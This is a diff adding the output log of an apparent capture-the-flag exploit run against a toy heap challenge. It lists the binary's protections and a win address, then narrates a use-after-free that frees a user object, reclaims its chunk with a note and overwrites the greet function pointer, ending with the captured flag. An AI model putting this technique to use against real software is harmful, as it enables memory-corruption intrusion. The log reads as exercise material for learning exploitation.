@@ -1,0 +1,7 @@
+    protections: arch=amd64 RELRO=Partial canary=False NX=True PIE=False
+    win: 0x40141a
+    greet before: b'Hello, alice!'
+[*] Delete the user (pointer kept), then a 32-byte note reuses the same 0x30 chunk
+[*] greet() now calls u->greet, which is the first 8 bytes of our note
+    output: b'FLAG{freed_but_not_forgotten}\n\n1) create user  2) delete user  3) write note  4) greet  5) quit\n> '
+[+] FLAG: FLAG{freed_but_not_forgotten}
